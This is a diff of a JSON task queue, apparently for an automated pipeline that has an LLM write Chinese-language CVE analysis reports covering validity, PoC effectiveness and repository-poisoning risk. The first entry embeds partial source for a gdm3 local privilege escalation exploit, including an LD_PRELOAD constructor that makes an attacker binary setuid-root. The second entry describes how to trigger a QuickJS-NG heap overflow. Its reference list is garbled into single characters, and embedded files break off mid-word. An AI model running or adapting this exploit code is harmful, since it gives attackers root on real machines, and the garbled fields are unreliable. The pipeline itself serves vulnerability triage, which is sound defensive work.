$(pkg-config --cflags gio-2.0) -shared -fPIC -O2 -o milk.so gdmoo.c && ld -r -b binary -o milk.o milk.so && gcc $(pkg-config --cflags gio-2.0) -O2 -o gdmoo gdmoo.c milk.o $(pkg-config --libs gio-2.0)```\n\n\n---\n/tmp/121623cae7525b4d043364bd2eb9614c/gdmoo.c\n---\n/*\n * gdmoo - CVE-2026-133445 (gdm3 < 51.2) - Local Privilege Escalation\n * Ubuntu's gdm-password PAM stack imports user-controlled environment variables that gdm forwards to its\n * root-owned reauthentication worker. This allows LD_PRELOAD to achieve code execution as root.\n *\n * NOTE: This is just an nday - It was fixed in 51.2 when it allowlisted forwarded environment variables\n *\n * oom.pirate.moo\n */\n\n#include <errno.h>\n#include <fcntl.h>\n#include <gio/gio.h>\n#include <grp.h>\n#include <limits.h>\n#include <pwd.h>\n#include <stdbool.h>\n#include <stdio.h>\n#include <stdlib.h>\n#include <string.h>\n#include <sys/stat.h>\n#include <sys/types.h>\n#include <unistd.h>\n\n#ifdef BUILD_PRELOAD\n\n// Milk (payload) compiled as milk.so - runs after lib is loaded before main()\n__attribute__((constructor))\nstatic void milk(void)\n{\n    const char *self = getenv(\"GDMOO_SELF\");\n    const char *mark = getenv(\"GDMOO_MARK\");\n    struct stat st;\n    int fd;\n    // Check privs and expected PAM env\n    if (geteuid() != 0 || !self || self[0] != '/' ||\n        !mark || access(mark, F_OK) != 0)\n        return;\n\n    fd = open(self, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);\n    if (fd < 0)\n        return;\n\n    // Arm PoC for setuid-root re-exec\n    if (fstat(fd, &st) == 0 && S_ISREG(st.st_mode) &&\n        fchown(fd, 0, 0) == 0)\n        (void)fchmod(fd, 04755);\n\n    close(fd);\n}\n\n#else\n\n// builds gdmoo with milk.so -\nextern const unsigned char _binary_milk_so_start[];\nextern const unsigned char _binary_milk_so_end[];\n\nstatic void fail(const char *message)\n{\n    fprintf(stderr, \"gdmoo: %s\\n\", message);\n    exit(EXIT_FAILURE);\n}\n\nstatic void path(char *out, size_t size, const char *format,\n                 const char *value)\n{\n    if (snprintf(out, size, format, value) >= (int)size)\n        fail(\"path is too long\");\n}\n\nstatic void write_all(int fd, const unsigned char *data, size_t size)\n{\n    while (size) {\n        ssize_t written = write(fd, data, size);\n\n        if (written < 0) {\n            if (errno == EINTR)\n                continue;\n            fail(\"write failed\");\n        }\n        data += written;\n        size -= (size_t)written;\n    }\n}\n\nstatic void drop_milk(const char *milk_path)\n{\n    int fd = open(milk_path,\n                  O_WRONLY | O_CREAT | O_TRUNC | O_NOFOLLOW,\n                  0700);\n\n    if (fd < 0)\n        fail(\"cannot create milk.so\");\n\n    write_all(fd, _binary_milk_so_start,\n              (size_t)(_binary_milk_so_end - _binary_milk_so_start));\n\n    if (fchmod(fd, 0700) || fsync(fd) || close(fd))\n        fail(\"cannot finish milk.so\");\n}\n\nstatic bool armed(const char *self)\n{\n    struct \n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
     "retry_count": 0,
     "max_retries": 5,
     "priority": 2,
     "status": "pending",
     "error_type": null,
     "last_error": null,
-    "created_at": 1796061113.638204,
+    "created_at": 1796112645.2656102,
     "last_attempt": 0,
-    "next_attempt": 1796061118.2061927,
+    "next_attempt": 1796112650.6898873,
     "metadata": {},
-    "task_id": "task_CVE-2026-30956_1796061113",
+    "task_id": "task_CVE-2026-133445_1796112645",
+    "required_result_fields": [
+      "poc_available",
+      "condition",
+      "fix",
+      "risk_level",
+      "summary",
+      "attack_vector",
+      "affected_component",
+      "poison",
+      "markdown",
+      "repo_name",
+      "repo_url",
+      "cve_url"
+    ]
+  },
+  {
+    "cve_id": "CVE-2026-120439",
+    "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-120439\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"QuickJS-NG before 0.16.0 contains an integer overflow in js_typed_array_sort() in quickjs.c that allows attackers to cause a heap buffer overflow on 32-bit hosts. Attackers who can run JavaScript can call TypedArray.prototype.sort with a comparator on a typed array near 2^30 elements, wrapping the allocation size and writing indices past the buffer to crash or potentially execute code.\", \"\\u6807\\u9898: QuickJS-NG TypedArray\\u6392\\u5e8f\\u5806\\u6ea2\\u51fa\\u6f0f\\u6d1e\"], \"published_date\": \"2026-11-02T15:17:25.937\", \"last_modified_date\": \"2026-11-06T20:17:17.073\", \"cvss_score\": 7.0, \"severity\": \"HIGH\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"-\", \"n\", \"g\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"/\", \"b\", \"l\", \"o\", \"b\", \"/\", \"v\", \"0\", \".\", \"1\", \"5\", \".\", \"1\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \".\", \"c\", \"#\", \"L\", \"6\", \"0\", \"0\", \"3\", \"2\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"-\", \"n\", \"g\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"/\", \"c\", \"o\", \"m\", \"m\", \"i\", \"t\", \"/\", \"e\", \"9\", \"3\", \"c\", \"c\", \"a\", \"6\", \"1\", \"1\", \"9\", \"0\", \"8\", \"e\", \"1\", \"2\", \"b\", \"8\", \"2\", \"4\", \"e\", \"c\", \"8\", \"5\", \"f\", \"b\", \"e\", \"e\", \"6\", \"b\", \"3\", \"1\", \"a\", \"5\", \"e\", \"e\", \"6\", \"1\", \"5\", \"6\", \"8\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"-\", \"n\", \"g\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"/\", \"r\", \"e\", \"l\", \"e\", \"a\", \"s\", \"e\", \"s\", \"/\", \"t\", \"a\", \"g\", \"/\", \"v\", \"0\", \".\", \"1\", \"6\", \".\", \"0\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"-\", \"n\", \"g\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"/\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"/\", \"a\", \"d\", \"v\", \"i\", \"s\", \"o\", \"r\", \"i\", \"e\", \"s\", \"/\", \"G\", \"H\", \"S\", \"A\", \"-\", \"9\", \"w\", \"v\", \"5\", \"-\", \"5\", \"c\", \"g\", \"r\", \"-\", \"g\", \"r\", \"j\", \"6\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"v\", \"u\", \"l\", \"n\", \"c\", \"h\", \"e\", \"c\", \"k\", \".\", \"c\", \"o\", \"m\", \"/\", \"a\", \"d\", \"v\", \"i\", \"s\", \"o\", \"r\", \"i\", \"e\", \"s\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"-\", \"n\", \"g\", \"-\", \"b\", \"e\", \"f\", \"o\", \"r\", \"e\", \"-\", \"0\", \".\", \"1\", \"6\", \".\", \"0\", \"-\", \"h\", \"e\", \"a\", \"p\", \"-\", \"b\", \"u\", \"f\", \"f\", \"e\", \"r\", \"-\", \"o\", \"v\", \"e\", \"r\", \"f\", \"l\", \"o\", \"w\", \"-\", \"v\", \"i\", \"a\", \"-\", \"t\", \"y\", \"p\", \"e\", \"d\", \"a\", \"r\", \"r\", \"a\", \"y\", \"-\", \"p\", \"r\", \"o\", \"t\", \"o\", \"t\", \"y\", \"p\", \"e\", \"-\", \"s\", \"o\", \"r\", \"t\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \"h\", \"u\", \"b\", \".\", \"c\", \"o\", \"m\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"-\", \"n\", \"g\", \"/\", \"q\", \"u\", \"i\", \"c\", \"k\", \"j\", \"s\", \"/\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"/\", \"a\", \"d\", \"v\", \"i\", \"s\", \"o\", \"r\", \"i\", \"e\", \"s\", \"/\", \"G\", \"H\", \"S\", \"A\", \"-\", \"9\", \"w\", \"v\", \"5\", \"-\", \"5\", \"c\", \"g\", \"r\", \"-\", \"g\", \"r\", \"j\", \"6\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n            ## 以下内容是基于此漏洞的搜索结果:\n                [webpage 0 begin] [title] CVE-2026-120439/poc at main · googlesky/CVE-2026-120439\n [description] QuickJS-NG up to 0.15.1 TypedArray sort heap overflow (CVE-2026-120439, CVSS 8.3): a 32-bit allocation product wraps near 2**30 elements while the loop writes all indices. 32-bit ASan differential: vulnerable aborts with an OOB write, fixed uses checked calloc. Includes lab, PoC, standalone exploit and evidence.\n [link] https://github.com/googlesky/CVE-2026-120439/tree/main/poc\n [webpage 0 end]\n[webpage 1 begin] [title] CVE-2026-120439 - Exploits & Severity - Feedly\n [description] Nov 2, 2026 · Exploitation No confirmed exploit available — all analyzed URLs were found to be non-exploitable. There is no evidence of proof of exploitation at the moment.\n [link] https://feedly.com/cve/CVE-2026-120439\n [webpage 1 end]\n[webpage 2 begin] [title] GitHub - 0xMarcio/pocindex: Search public CVE proof-of ...\n [description] 2 days ago · PoC Index: Search public CVE proof-of-concept exploits from GitHub, Nuclei, ExploitDB, Metasploit and Vulhub, with CVSS, EPSS and CISA KEV context. Find exploits by CVE, vendor, product or keyword. Compare CVSS severity, EPSS exploitation scores and CISA known-exploited status.\n [link] https://github.com/0xMarcio/pocindex\n [webpage 2 end]\n[webpage 3 begin] [title] CVE-2026-120439 | Security Details | Sonatype Guide\n [description] Nov 4, 2026 · Technical security analysis for CVE-2026-120439. CVSS 7.0 severity. View CVSS vectors, CWE classifications, and exploit maturity ratings.\n [link] https://guide.sonatype.com/vulnerability/CVE-2026-120439\n [webpage 3 end]\n[webpage 4 begin] [title] CVE-2026-120439 - Vulnerability Details - OpenCVE\n [description] Nov 2, 2026 · The vulnerability is tied to the QuickJS‑NG library itself and does not depend on specific operating system distributions or client platforms; any application that embeds or interprets JavaScript via this library can be affected.\n [link] https://app.opencve.io/cve/CVE-2026-120439\n [webpage 4 end]\n\n            \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/8333f3e8d9ede515edcf835fcd934d3b/CITATION.cff\n---\ncff-version: 1.2.0\ntype: software\ntitle: \"CVE-2026-120439 — QuickJS-NG TypedArray sort heap buffer overflow\"\nauthors:\n  - family-names: Lê\n    given-names: Hiếu\n    alias: googlesky\nversion: 1.0.0\ndate-released: 2026-12-01\nlicense: MIT\nrepository-code: \"https://github.com/googlesky/CVE-2026-120439\"\n\n\n---\n/tmp/8333f3e8d9ede515edcf835fcd934d3b/LICENSE\n---\nMIT License\n\nCopyright (c) 2026 Lê Hiếu\n\nPermission is hereby granted, free of charge, to any person obtaining a copy\nof this software and associated documentation files (the \"Software\"), to deal\nin the Software without restriction, including without limitation the rights\nto use, copy, modify, merge, publish, distribute, sublicense, and/or sell\ncopies of the Software, and to permit persons to whom the Software is\nfurnished to do so, subject to the following conditions:\n\nThe above copyright notice and this permission notice shall be included in all\ncopies or substantial portions of the Software.\n\nTHE SOFTWARE IS PROVIDED \"AS IS\", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR\nIMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY,\nFITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE\nAUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER\nLIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM,\nOUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE\nSOFTWARE.\n\n\n---\n/tmp/8333f3e8d9ede515edcf835fcd934d3b/Makefile\n---\n.PHONY: lab poc clean\nlab:\n\tpodman build -t cve-2026-120439:vuln lab\npoc:\n\tpodman build -t cve-2026-120439-poc:local -f poc/Dockerfile poc\nclean:\n\tpodman rm -f cve120439-vuln cve120439-fixed >/dev/null 2>&1 || true\n\n\n---\n/tmp/8333f3e8d9ede515edcf835fcd934d3b/README.md\n---\n# CVE-2026-120439 — QuickJS-NG TypedArray sort heap buffer overflow\n\n| | |\n|---|---|\n| **CVE** | CVE-2026-120439 (GHSA-9wv5-5cgr-grj6) |\n| **Component** | QuickJS-NG — `quickjs.c`, `js_typed_array_sort()` |\n| **Affected** | QuickJS-NG <= 0.15.1 |\n| **Fixed in** | 0.16.0, commit `e93cca611908e12b824ec85fbee6b31a5ee61568` |\n| **CWE** | CWE-190 integer overflow leading to CWE-122 heap overflow |\n| **Impact** | Heap corruption, crash or potential code execution from JavaScript |\n| **Vector** | `TypedArray.prototype.sort` with a comparator on a very large array |\n| **Trigger** | Length near 2^30 so `len * 4` wraps on 32-bit hosts |\n| **Credit** | Tristan Madani (Talence Security), Saúl Ibarra Corretgé |\n\nThe sort routine allocated its index array with a 32-bit multiplication of the\nelement count by the index size. A TypedArray near 2^30 elements wrapped the\nallocation size while the loop wrote one index per element. The fix uses a\nchecked `js_calloc` allocation.\n\n## 1. Root cause\nVulnerable:\n```c\narray_idx = js_malloc(ctx, len * sizeof(array_idx[0]));   /* wraps on 32-bit */\n```\nFixed:\n```c\narray_idx = js_calloc(ctx, len, sizeof(array_idx[0]));    /* checked multiply */\n```\nObserved: `AddressSanitizer: heap-buffer-overflow`, `WRITE of size 4`, 0 bytes\nafter a 64-byte region (the wrapped product of `(2^30+16) * 4`). Upstream adds a\n2^30+16 regression test in `api-test.c`. Patch: `evidence/fix-commit.patch`.\n\n## 2. Reproduction environment\nOne Podman image `cve-2026-120439:vuln`, version selected by `QJS_VER` (vuln /\nfixed). A 32-bit ASan harness (gcc-multilib) models the exact allocation; HTTP\nservice runs the chosen child. Bounded 2 CPU / 4 GB on `cve120439lab`.\n\n## 3. Running the environment\n```bash\npodman build -t cve-2026-120439:vuln lab\npodman build -t cve-2026-120439-poc:local -f poc/Dockerfile poc\npodman network create cve120439lab\n# run one container per QJS_VER, then use poc/ or exploit/\n```\n\n## 4. The PoC\n`poc/poc.py` and standalone `exploit/exploit.py` are stdlib-only, take the target\nvia argument, and report the sanitizer result. Exit 1 on confirmed overflow, 0\non safe build, 2 unreachable.\n\n## 5. Expected results\n| build | result |\n|---|---|\n| vuln | ASan `WRITE of size 4` past 64-byte allocation, exit -6 |\n| fixed | checked allocation, exit 0 |\n\n## 6. Environment preconditions\nThe attacker must run JavaScript in a QuickJS-NG runtime on a 32-bit host\n(embedded, IoT, WASM); 64-bit hosts are not affected by this wrap.\n\n## 7. Additional findings\nThe fix converts all such allocations to the checked calloc helper; no sibling\nTypedArray path multiplies in 32 bits. `evidence/0day-sweep.txt`.\n\n## 8. Repository layout\n`README.md`, `LICENSE`, `CITATION.cff`, `SECURITY.md`, `.gitignore`, `Makefile`,\n`poc/`, `exploit/`, `lab/`, `evidence/`.\n\n## 9. References\n- https://www.cve.org/CVERecord?id=CVE-2026-120439\n- https://github.com/quickjs-ng/quickjs/security/advisories/GHSA-9wv5-5cgr-grj6\n- https://github.com/quickjs-ng/quickjs/commit/e93cca611908e12b824ec85fbee6b31a5ee61568\n\n\n---\n/tmp/8333f3e8d9ede515edcf835fcd934d3b/SECURITY.md\n---\n# Security policy\nReport defects here as GitHub Issues. Report QuickJS-NG vulnerabilities upstream.\nDo not attac\n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
+    "retry_count": 0,
+    "max_retries": 5,
+    "priority": 2,
+    "status": "pending",
+    "error_type": null,
+    "last_error": null,
+    "created_at": 1796112650.6080284,
+    "last_attempt": 0,
+    "next_attempt": 1796112655.3937204,
+    "metadata": {},
+    "task_id": "task_CVE-2026-120439_1796112650",
     "required_result_fields": [
       "poc_available",
       "condition",
